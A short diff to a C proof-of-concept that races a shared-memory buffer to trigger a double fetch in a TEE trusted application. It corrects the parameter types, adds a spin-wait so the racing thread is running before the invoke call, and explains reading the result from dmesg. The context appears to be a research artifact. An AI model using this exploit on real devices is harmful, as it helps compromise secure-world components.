@@ -45,7 +45,10 @@ void send_req(TEEC_Context *context, TEEC_Session *session)
 
 	TEEC_Operation op;
     memset(&op, 0, sizeof(op));
-    op.paramTypes = TEEC_PARAM_TYPES(TEEC_MEMREF_TEMP_INOUT, TEEC_MEMREF_TEMP_INOUT,
+    /* The types the TA expects: param0 carries the sub-command word this PoC
+     * races, param1 receives its output (beanpod/harness/df1e_fuzz uses
+     * ptypes 0x65). INOUT/INOUT is rejected with TEEC_ERROR_BAD_PARAMETERS. */
+    op.paramTypes = TEEC_PARAM_TYPES(TEEC_MEMREF_TEMP_INPUT, TEEC_MEMREF_TEMP_OUTPUT,
                                      TEEC_NONE, TEEC_NONE);
     printf("params: 0x%lx\n", op.paramTypes);
     op.params[0].tmpref.buffer = mem_area1;  // the keyblock buffer
@@ -58,8 +61,17 @@ void send_req(TEEC_Context *context, TEEC_Session *session)
     if (pthread_create(&tid, NULL, mod_thread, mem_area1) != 0) {
         perror("pthread_create failed");
         return;
-    } 
+    }
+    /* Do not invoke before the racing thread has actually been scheduled:
+     * otherwise buf0[0] is still the initial value for the whole call and both
+     * fetches trivially agree, which is most of the runs that show nothing. */
+    while (*(volatile int *)mem_area1 == 0x100a)
+        ;
 
+    /* The TA logs the value of its first fetch and then the branch it takes
+     * on the second one (Listing 7). On this device those logs land in the
+     * kernel log, so the double fetch is read out of dmesg - see
+     * ae/ae_ondevice.sh. */
     TEEC_Result res = TEEC_InvokeCommand_impl(session, 0x1, &op, &err_origin);
 	printf("TEEC_Result: %x origin: err_origin: %x\n", res, err_origin);
 }
